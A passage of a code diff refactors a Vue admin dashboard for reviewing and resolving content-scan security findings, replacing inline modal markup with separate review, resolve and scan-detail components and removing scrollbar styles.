-              class="h-9 px-4 bg-primary hover:bg-primary/90 text-primary-foreground rounded-xl text-xs font-bold transition-colors cursor-pointer flex items-center gap-1.5 shadow-sm"
-            >
-              <ShieldCheck class="w-3.5 h-3.5" />
-              <span>Review Finding</span>
-            </button>
-            <button 
-              v-if="canResolveFinding"
-              type="button"
-              @click="openFindingResolve(selectedFindingDetail)"
-              class="h-9 px-4 bg-emerald-600 hover:bg-emerald-700 text-white rounded-xl text-xs font-bold transition-colors cursor-pointer flex items-center gap-1.5 shadow-sm"
-            >
-              <CheckCircle class="w-3.5 h-3.5" />
-              <span>Resolve Finding</span>
-            </button>
-          </div>
-          <button 
-            type="button"
-            @click="closeFindingDetail"
-            class="h-9 px-4 bg-muted hover:bg-muted/80 text-foreground rounded-xl text-xs font-bold transition-colors cursor-pointer"
-          >
-            Close
-          </button>
-        </div>
-      </div>
-    </UiAdminModal>
+      @review="openFindingReview"
+      @resolve="openFindingResolve"
+    />
 
     <!-- ========================================== -->
     <!-- MODAL: REVIEW CONTENT SCAN FINDING -->
     <!-- ========================================== -->
-    <UiAdminModal
+    <FindingReviewModal
+      v-model:review-status="reviewForm.review_status"
+      v-model:review-note="reviewForm.review_note"
       :is-open="isReviewModalOpen"
-      :title="`Review Finding: #${reviewTargetFinding?.id || ''}`"
-      subtitle="Submit a security review decision and audit note for this detection finding."
-      max-width="max-w-xl"
+      :target="reviewTargetFinding"
+      :submitting="isReviewSubmitting"
+      :error="reviewFormError"
       @close="closeFindingReview"
-    >
-      <form v-if="reviewTargetFinding" @submit.prevent="submitFindingReview" class="p-6 space-y-5">
-        <!-- Target Finding Summary Card -->
-        <div class="bg-muted/40 border border-border rounded-xl p-3.5 space-y-2 text-xs">
-          <div class="flex items-center justify-between text-muted-foreground">
-            <span class="font-semibold">Target Entity:</span>
-            <span class="font-mono text-foreground font-bold">{{ reviewTargetFinding.content_type || '—' }} (ID: {{ reviewTargetFinding.id }})</span>
-          </div>
-          <div class="flex items-center justify-between text-muted-foreground">
-            <span class="font-semibold">Detector / Category:</span>
-            <span class="text-foreground font-medium">{{ reviewTargetFinding.detector || 'DETECTOR' }} &bull; {{ reviewTargetFinding.category || 'Security Finding' }}</span>
-          </div>
-          <div v-if="reviewTargetFinding.matched_value" class="space-y-1 pt-1 border-t border-border/50">
-            <span class="font-semibold text-muted-foreground">Matched Snippet:</span>
-            <p class="font-mono text-[11px] bg-background/80 border border-border/60 rounded px-2 py-1 text-foreground break-all">
-              {{ reviewTargetFinding.matched_value }}
-            </p>
-          </div>
-        </div>
-
-        <!-- Review Status Selection -->
-        <div class="space-y-2">
-          <label class="text-xs font-bold text-foreground flex items-center justify-between">
-            <span>Review Decision <span class="text-rose-500">*</span></span>
-          </label>
-          <div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
-            <!-- FALSE_POSITIVE Option -->
-            <label
-              :class="cn(
-                'flex flex-col gap-1 p-3 rounded-xl border cursor-pointer transition-all',
-                reviewForm.review_status === 'FALSE_POSITIVE'
-                  ? 'bg-emerald-500/10 border-emerald-500/40 text-emerald-950 dark:text-emerald-200 ring-1 ring-emerald-500/40'
-                  : 'bg-card border-border hover:bg-muted/40 text-foreground'
-              )"
-            >
-              <div class="flex items-center gap-2">
-                <input
-                  type="radio"
-                  name="review_status"
-                  value="FALSE_POSITIVE"
-                  v-model="reviewForm.review_status"
-                  class="text-emerald-600 focus:ring-emerald-500"
-                />
-                <div class="flex items-center gap-1.5">
-                  <CheckCircle2 class="w-4 h-4 text-emerald-600 dark:text-emerald-400" />
-                  <span class="text-xs font-bold">False Positive</span>
-                </div>
-              </div>
-              <p class="text-[11px] text-muted-foreground pl-5 leading-tight">
-                Mark detection as harmless or intended content.
-              </p>
-            </label>
-
-            <!-- CONFIRMED Option -->
-            <label
-              :class="cn(
-                'flex flex-col gap-1 p-3 rounded-xl border cursor-pointer transition-all',
-                reviewForm.review_status === 'CONFIRMED'
-                  ? 'bg-rose-500/10 border-rose-500/40 text-rose-950 dark:text-rose-200 ring-1 ring-rose-500/40'
-                  : 'bg-card border-border hover:bg-muted/40 text-foreground'
-              )"
-            >
-              <div class="flex items-center gap-2">
-                <input
-                  type="radio"
-                  name="review_status"
-                  value="CONFIRMED"
-                  v-model="reviewForm.review_status"
-                  class="text-rose-600 focus:ring-rose-500"
-                />
-                <div class="flex items-center gap-1.5">
-                  <AlertOctagon class="w-4 h-4 text-rose-600 dark:text-rose-400" />
-                  <span class="text-xs font-bold">Confirmed Threat</span>
-                </div>
-              </div>
-              <p class="text-[11px] text-muted-foreground pl-5 leading-tight">
-                Mark detection as genuinely suspicious or harmful.
-              </p>
-            </label>
-          </div>
-        </div>
-
-        <!-- Review Note -->
-        <div class="space-y-1.5">
-          <div class="flex items-center justify-between">
-            <label class="text-xs font-bold text-foreground">
-              Audit Note <span class="text-[10px] font-normal text-muted-foreground">(Optional)</span>
-            </label>
-            <span :class="cn('text-[10px] font-mono', (reviewForm.review_note?.length || 0) > 2000 ? 'text-rose-500 font-bold' : 'text-muted-foreground')">
-              {{ reviewForm.review_note?.length || 0 }} / 2000
-            </span>
-          </div>
-          <textarea
-            v-model="reviewForm.review_note"
-            rows="3"
-            maxlength="2000"
-            placeholder="Document rationale, investigation findings, or triage action notes (max 2000 characters)..."
-            class="w-full p-3 bg-background border border-input rounded-xl text-xs font-medium text-foreground placeholder:text-muted-foreground outline-none focus:ring-2 focus:ring-ring/20 transition-all resize-none"
-          ></textarea>
-        </div>
-
-        <!-- Form Error Banner -->
-        <div v-if="reviewFormError" class="p-3 bg-rose-500/10 border border-rose-500/20 rounded-xl text-xs text-rose-600 dark:text-rose-400 flex items-center gap-2">
-          <AlertCircle class="w-4 h-4 shrink-0" />
-          <span>{{ reviewFormError }}</span>
-        </div>
-
-        <!-- Modal Footer Actions -->
-        <div class="pt-4 border-t border-border flex items-center justify-end gap-2.5">
-          <button
-            type="button"
-            @click="closeFindingReview"
-            :disabled="isReviewSubmitting"
-            class="h-9 px-4 bg-muted hover:bg-muted/80 text-foreground rounded-xl text-xs font-bold transition-colors cursor-pointer disabled:opacity-50"
-          >
-            Cancel
-          </button>
-          <button
-            type="submit"
-            :disabled="isReviewSubmitting || !reviewForm.review_status || (reviewForm.review_note?.length || 0) > 2000"
-            class="h-9 px-4 bg-primary hover:bg-primary/90 text-primary-foreground rounded-xl text-xs font-bold transition-colors cursor-pointer flex items-center gap-1.5 shadow-sm disabled:opacity-50"
-          >
-            <Loader2 v-if="isReviewSubmitting" class="w-3.5 h-3.5 animate-spin" />
-            <ShieldCheck v-else class="w-3.5 h-3.5" />
-            <span>{{ isReviewSubmitting ? 'Submitting...' : 'Submit Review' }}</span>
-          </button>
-        </div>
-      </form>
-    </UiAdminModal>
+      @submit="submitFindingReview"
+    />
 
     <!-- ========================================== -->
     <!-- MODAL: RESOLVE CONTENT SCAN FINDING -->
     <!-- ========================================== -->
-    <UiAdminModal
+    <FindingResolveModal
+      v-model:review-note="resolveForm.review_note"
       :is-open="isResolveModalOpen"
-      :title="`Resolve Finding: #${resolveTargetFinding?.id || ''}`"
-      subtitle="Mark this security finding as addressed and resolved in the system."
-      max-width="max-w-xl"
+      :target="resolveTargetFinding"
+      :submitting="isResolveSubmitting"
+      :error="resolveFormError"
       @close="closeFindingResolve"
-    >
-      <form v-if="resolveTargetFinding" @submit.prevent="submitFindingResolve" class="p-6 space-y-5">
-        <!-- Target Finding Summary Card -->
-        <div class="bg-muted/40 border border-border rounded-xl p-3.5 space-y-2 text-xs">
-          <div class="flex items-center justify-between text-muted-foreground">
-            <span class="font-semibold">Target Entity:</span>
-            <span class="font-mono text-foreground font-bold">{{ resolveTargetFinding.content_type || '—' }} (ID: {{ resolveTargetFinding.id }})</span>
-          </div>
-          <div class="flex items-center justify-between text-muted-foreground">
-            <span class="font-semibold">Detector / Category:</span>
-            <span class="text-foreground font-medium">{{ resolveTargetFinding.detector || 'DETECTOR' }} &bull; {{ resolveTargetFinding.category || 'Security Finding' }}</span>
-          </div>
-          <div v-if="resolveTargetFinding.matched_value" class="space-y-1 pt-1 border-t border-border/50">
-            <span class="font-semibold text-muted-foreground">Matched Snippet:</span>
-            <p class="font-mono text-[11px] bg-background/80 border border-border/60 rounded px-2 py-1 text-foreground break-all">
-              {{ resolveTargetFinding.matched_value }}
-            </p>
-          </div>
-        </div>
-
-        <!-- Resolution Confirmation Info -->
-        <div class="p-3.5 bg-emerald-500/10 border border-emerald-500/20 rounded-xl text-xs text-emerald-950 dark:text-emerald-200 flex items-start gap-2.5">
-          <CheckCircle class="w-4 h-4 text-emerald-600 dark:text-emerald-400 shrink-0 mt-0.5" />
-          <div class="space-y-0.5">
-            <p class="font-bold">Mark Finding as Resolved</p>
-            <p class="text-[11px] text-muted-foreground leading-relaxed">
-              This action confirms the identified security violation has been remediated or cleared. The finding review status will be updated to <span class="font-bold text-foreground">Resolved</span>.
-            </p>
-          </div>
-        </div>
-
-        <!-- Resolution Note -->
-        <div class="space-y-1.5">
-          <div class="flex items-center justify-between">
-            <label class="text-xs font-bold text-foreground">
-              Resolution Note <span class="text-[10px] font-normal text-muted-foreground">(Optional)</span>
-            </label>
-            <span :class="cn('text-[10px] font-mono', (resolveForm.review_note?.length || 0) > 2000 ? 'text-rose-500 font-bold' : 'text-muted-foreground')">
-              {{ resolveForm.review_note?.length || 0 }} / 2000
-            </span>
-          </div>
-          <textarea
-            v-model="resolveForm.review_note"
-            rows="3"
-            maxlength="2000"
-            placeholder="Document remediation steps or resolution summary (max 2000 characters)..."
-            class="w-full p-3 bg-background border border-input rounded-xl text-xs font-medium text-foreground placeholder:text-muted-foreground outline-none focus:ring-2 focus:ring-ring/20 transition-all resize-none"
-          ></textarea>
-        </div>
-
-        <!-- Form Error Banner -->
-        <div v-if="resolveFormError" class="p-3 bg-rose-500/10 border border-rose-500/20 rounded-xl text-xs text-rose-600 dark:text-rose-400 flex items-center gap-2">
-          <AlertCircle class="w-4 h-4 shrink-0" />
-          <span>{{ resolveFormError }}</span>
-        </div>
-
-        <!-- Modal Footer Actions -->
-        <div class="pt-4 border-t border-border flex items-center justify-end gap-2.5">
-          <button
-            type="button"
-            @click="closeFindingResolve"
-            :disabled="isResolveSubmitting"
-            class="h-9 px-4 bg-muted hover:bg-muted/80 text-foreground rounded-xl text-xs font-bold transition-colors cursor-pointer disabled:opacity-50"
-          >
-            Cancel
-          </button>
-          <button
-            type="submit"
-            :disabled="isResolveSubmitting || (resolveForm.review_note?.length || 0) > 2000"
-            class="h-9 px-4 bg-emerald-600 hover:bg-emerald-700 text-white rounded-xl text-xs font-bold transition-colors cursor-pointer flex items-center gap-1.5 shadow-sm disabled:opacity-50"
-          >
-            <Loader2 v-if="isResolveSubmitting" class="w-3.5 h-3.5 animate-spin" />
-            <CheckCircle v-else class="w-3.5 h-3.5" />
-            <span>{{ isResolveSubmitting ? 'Resolving...' : 'Confirm Resolution' }}</span>
-          </button>
-        </div>
-      </form>
-    </UiAdminModal>
+      @submit="submitFindingResolve"
+    />
 
     <!-- ========================================== -->
     <!-- MODAL: CONTENT SCAN DETAILS -->
     <!-- ========================================== -->
-    <UiAdminModal
+    <ContentScanDetailModal
       :is-open="isScanDetailModalOpen"
-      :title="`Scan Details: #${selectedContentScan?.id || ''}`"
-      :subtitle="`${selectedContentScan?.content_type} Content Inspection Report`"
-      max-width="max-w-4xl"
+      :scan="selectedContentScan"
       @close="closeScanDetail"
-    >
-      <div v-if="selectedContentScan" class="p-6 space-y-6 overflow-y-auto max-h-[75vh]">
-        <!-- Summary Stats -->
-        <div class="grid grid-cols-2 md:grid-cols-4 gap-4">
-          <div class="bg-muted/40 p-4 rounded-xl border border-border">
-            <p class="text-[10px] font-bold uppercase tracking-widest text-muted-foreground">Status</p>
-            <p class="text-sm font-bold">{{ selectedContentScan.status }}</p>
-          </div>
-          <div class="bg-muted/40 p-4 rounded-xl border border-border">
-            <p class="text-[10px] font-bold uppercase tracking-widest text-muted-foreground">Risk Score</p>
-            <p class="text-sm font-bold">{{ selectedContentScan.risk_score }}</p>
-          </div>
-          <div class="bg-muted/40 p-4 rounded-xl border border-border">
-            <p class="text-[10px] font-bold uppercase tracking-widest text-muted-foreground">Findings</p>
-            <p class="text-sm font-bold">{{ selectedContentScan.findings.length }}</p>
-          </div>
-          <div class="bg-muted/40 p-4 rounded-xl border border-border">
-            <p class="text-[10px] font-bold uppercase tracking-widest text-muted-foreground">Scanned At</p>
-            <p class="text-sm font-bold">{{ new Date(selectedContentScan.scanned_at).toLocaleString() }}</p>
-          </div>
-        </div>
-
-        <!-- Findings List -->
-        <div class="space-y-2">
-          <h4 class="text-xs font-bold uppercase tracking-wider text-muted-foreground">Detected Findings</h4>
-          <div v-if="selectedContentScan.findings.length === 0" class="p-4 bg-muted/20 text-center text-xs text-muted-foreground rounded-xl">
-            No findings detected.
-          </div>
-          <div v-else class="bg-card border border-border rounded-xl overflow-hidden">
-            <table class="w-full text-xs">
-              <thead class="bg-muted/40">
-                <tr>
-                  <th class="px-4 py-2 text-left">Category</th>
-                  <th class="px-4 py-2 text-left">Severity</th>
-                  <th class="px-4 py-2 text-left">Message</th>
-                </tr>
-              </thead>
-              <tbody class="divide-y divide-border">
-                <tr v-for="finding in selectedContentScan.findings" :key="finding.id">
-                  <td class="px-4 py-2">{{ finding.category }}</td>
-                  <td class="px-4 py-2">{{ finding.severity }}</td>
-                  <td class="px-4 py-2">{{ finding.message }}</td>
-                </tr>
-              </tbody>
-            </table>
-          </div>
-        </div>
-      </div>
-    </UiAdminModal>
+    />
 
 
     <!-- Run Content Scan Modal -->
@@ -2414,19 +926,3 @@ const handleScanCompleted = async () => {
     />
   </div>
 </template>
-
-<style scoped>
-.custom-scrollbar::-webkit-scrollbar {
-  height: 4px;
-}
-.custom-scrollbar::-webkit-scrollbar-track {
-  background: transparent;
-}
-.custom-scrollbar::-webkit-scrollbar-thumb {
-  background: rgba(148, 163, 184, 0.2);
-  border-radius: 10px;
-}
-.custom-scrollbar:hover::-webkit-scrollbar-thumb {
-  background: rgba(148, 163, 184, 0.4);
-}
-</style>
